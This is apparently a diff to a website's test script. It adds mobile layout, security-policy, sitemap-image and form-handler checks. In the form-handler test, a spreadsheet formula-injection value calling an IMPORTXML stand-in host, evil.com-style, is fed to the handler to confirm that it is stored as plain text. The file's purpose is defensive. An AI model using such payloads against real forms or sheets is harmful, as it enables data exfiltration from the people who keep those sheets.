@@ -8,6 +8,7 @@ import { execSync } from 'node:child_process';
 import http from 'node:http';
 import fs from 'node:fs';
 import path from 'node:path';
+import vm from 'node:vm';
 import { fileURLToPath } from 'node:url';
 import { serveDist } from './serve.mjs';
 
@@ -183,20 +184,71 @@ await check('an address that does not exist shows the "not here" page with a way
   await context.close();
 });
 
-await check('nothing is wider than the screen at 360, 390, 768, 1024 and 1440 px', async () => {
+await check('nothing is wider than the screen, and buttons are big enough for a thumb, from a 320 px phone to a 1920 px screen', async () => {
   const kinds = ['/', '/products/', '/products/mixed-vegetable-pickle/', '/dealership/', '/support/', '/contact/', '/cart/'];
-  for (const width of [360, 390, 768, 1024, 1440]) {
-    for (const url of kinds) {
-      const { page, context } = await open(site.url, url, { width, height: 800 });
-      const over = await page.evaluate(() => document.documentElement.scrollWidth - document.documentElement.clientWidth);
-      expect(over <= 0, `${url} at ${width}px is ${over}px too wide`);
-      const small = await page.evaluate(() =>
-        [...document.querySelectorAll('input:not([tabindex="-1"]):not([type=checkbox]), select, textarea')].filter((el) => parseFloat(getComputedStyle(el).fontSize) < 16).length,
-      );
-      expect(small === 0, `${url} at ${width}px has ${small} boxes that make an iPhone zoom`);
-      await context.close();
-    }
+  for (const width of [320, 360, 390, 600, 768, 1024, 1440, 1920]) {
+    // Every page at this width at the same time; each check has its own window.
+    const found = await Promise.all(
+      kinds.map(async (url) => {
+        const { page, context } = await open(site.url, url, { width, height: 800 });
+        const { over, small, thin } = await page.evaluate(() => ({
+          over: document.documentElement.scrollWidth - document.documentElement.clientWidth,
+          small: [...document.querySelectorAll('input:not([tabindex="-1"]):not([type=checkbox]), select, textarea')].filter((el) => parseFloat(getComputedStyle(el).fontSize) < 16).length,
+          thin: [...document.querySelectorAll('.btn, .chip, header button')].filter((el) => el.offsetParent && el.getBoundingClientRect().height < 43.5).map((el) => el.textContent.trim()),
+        }));
+        await context.close();
+        if (over > 0) return `${url} at ${width}px is ${over}px too wide`;
+        if (small > 0) return `${url} at ${width}px has ${small} boxes that make an iPhone zoom`;
+        if (thin.length > 0) return `${url} at ${width}px: too small to press: ${thin.join(', ')}`;
+        return '';
+      }),
+    );
+    expect(!found.some(Boolean), found.filter(Boolean).join('; '));
   }
+});
+
+await check('security: every page says where scripts may come from and where forms may go; no script is written into the page', async () => {
+  for (const url of [...routes, '/cart/']) {
+    const html = fs.readFileSync(path.join(root, 'dist', url, 'index.html'), 'utf8');
+    const policy = html.match(/http-equiv="Content-Security-Policy" content="(.*?)"/)?.[1] ?? '';
+    expect(policy.includes("script-src 'self';") && policy.includes("object-src 'none'") && policy.includes("base-uri 'self'"), `${url}: security policy missing or too loose`);
+    expect(/<!--email_off--><div id="root">[\s\S]*<\/div><!--\/email_off-->/.test(html), `${url}: the marks that stop Cloudflare from rewriting the email address are missing`);
+    expect(html.indexOf('Content-Security-Policy') < html.indexOf('<script'), `${url}: the policy comes after a script`);
+    expect((html.match(/<script(?![^>]*(src=|ld\+json))/g) ?? []).length === 0, `${url}: has a script written into the page`);
+  }
+});
+
+await check('pictures named in the sitemap and in the search details exist', async () => {
+  const text = fs.readFileSync(path.join(root, 'dist/sitemap.xml'), 'utf8') + routes.map((r) => fs.readFileSync(path.join(root, 'dist', r, 'index.html'), 'utf8')).join('');
+  const used = new Set([...text.matchAll(/https:\/\/acharyafoods\.com\.np(\/[\w/-]+\.(?:jpg|png|webp))/g)].map((m) => m[1]));
+  const missing = [...used].filter((f) => !fs.existsSync(path.join(root, 'dist', f)));
+  expect(used.size > 10 && missing.length === 0, `missing: ${missing.join(', ')}`);
+  return `${used.size} pictures`;
+});
+
+await check('Gmail script: a formula typed into a form is stored as text, and the order total is added up again', async () => {
+  const rows = [];
+  const sheet = { appendRow: (r) => rows.push(r) };
+  const box = vm.createContext({
+    console,
+    CacheService: { getScriptCache: () => ({ get: () => null, put: () => {} }) },
+    LockService: { getScriptLock: () => ({ waitLock: () => {}, releaseLock: () => {} }) },
+    PropertiesService: { getScriptProperties: () => ({ getProperty: () => 'x' }) },
+    SpreadsheetApp: { openById: () => ({ getSheetByName: () => sheet, getUrl: () => 'https://sheet' }) },
+    Utilities: { formatDate: () => '2026' },
+    Session: { getEffectiveUser: () => ({ getEmail: () => 'office@example.com' }) },
+    MailApp: { sendEmail: () => {} },
+    ContentService: { createTextOutput: (s) => ({ setMimeType: () => s }), MimeType: { JSON: 'json' } },
+  });
+  vm.runInContext(fs.readFileSync(path.join(root, '../docs/apps-script/Code.gs'), 'utf8'), box);
+  const bad = '=IMPORTXML("https://evil.example","//a")';
+  const send = (d) => JSON.parse(box.doPost({ postData: { contents: JSON.stringify(d) } }));
+  const order = { number: 'AF-261228-1234', lines: [{ name: 'Mango Pickle', qty: 2, price: 250 }], subtotal: 1, address: bad, city: 'Bharatpur', payment: 'Cash on delivery' };
+  expect(send({ type: 'order', name: bad, phone: '9800000000', message: bad, order, elapsedMs: 9000 }).ok, 'order refused');
+  expect(send({ type: 'dealer', name: 'Ram', phone: '9800000000', businessName: '+1+1', location: '@x', elapsedMs: 9000 }).ok, 'dealer refused');
+  expect(send({ type: 'customer', name: 'Ram', phone: '9800000000', subject: '-1', message: bad, elapsedMs: 9000 }).ok, 'message refused');
+  expect(rows.length === 3 && rows.flat().every((v) => typeof v !== 'string' || !/^\s*[=+\-@]/.test(v)), 'a formula reached the sheet');
+  expect(rows[0].includes(500), `total not added up again: ${rows[0]}`);
 });
 
 await check('accessibility check (axe, WCAG 2 A and AA) on every kind of page, phone and computer', async () => {
